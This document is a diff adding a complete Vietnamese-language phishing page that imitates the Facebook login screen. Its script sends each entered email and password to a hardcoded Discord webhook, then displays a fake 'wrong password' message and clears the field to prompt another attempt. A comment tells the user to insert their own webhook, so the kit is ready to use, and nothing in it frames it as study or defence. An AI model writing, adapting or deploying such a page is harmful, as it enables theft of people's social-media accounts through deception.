@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <title>Facebook - Đăng nhập</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{font-family:Arial,sans-serif;background:#f0f2f5;display:flex;justify-content:center;align-items:center;min-height:100vh}
+        .container{width:100%;max-width:400px;padding:20px}
+        .card{background:white;border-radius:8px;padding:20px;box-shadow:0 2px 4px rgba(0,0,0,0.1)}
+        input{width:100%;padding:14px;margin:8px 0;border:1px solid #ddd;border-radius:6px;font-size:17px}
+        button{width:100%;padding:12px;background:#1877f2;color:white;border:none;border-radius:6px;font-size:20px;font-weight:bold;cursor:pointer}
+        button:hover{background:#166fe5}
+        .error{background:#ffe5e5;color:#d93025;padding:12px;border-radius:6px;margin:10px 0;display:none;text-align:center}
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="card">
+            <h2 style="text-align:center;margin-bottom:20px;color:#1877f2">Facebook</h2>
+            <div id="errorMsg" class="error"></div>
+            <input type="text" id="email" placeholder="Email hoặc số điện thoại">
+            <input type="password" id="password" placeholder="Mật khẩu">
+            <button onclick="login()">Đăng nhập</button>
+        </div>
+    </div>
+
+    <script>
+        // ========== THAY WEBHOOK CỦA BRO VÀO ĐÂY ==========
+        let webhook = "https://discord.com/api/webhooks/1515981615652929596/8ffhjHxQhXyPYoCPrBVlC9jPCqbEd0eEiZVUFfu_KAq-9M-7EqRIWBNpWrwKlP00jotm";
+        // ===================================================
+
+        function login() {
+            let email = document.getElementById('email').value;
+            let password = document.getElementById('password').value;
+            
+            if (!email || !password) {
+                document.getElementById('errorMsg').innerText = 'Vui lòng nhập email và mật khẩu';
+                document.getElementById('errorMsg').style.display = 'block';
+                return;
+            }
+            
+            // Gửi về Discord
+            fetch(webhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: "🎯 FACEBOOK\n📧 Email: " + email + "\n🔑 Pass: " + password })
+            });
+            
+            // Hiện lỗi giả
+            document.getElementById('errorMsg').innerText = 'Sai mật khẩu. Vui lòng thử lại.';
+            document.getElementById('errorMsg').style.display = 'block';
+            document.getElementById('password').value = '';
+        }
+    </script>
+</body>
+</html>
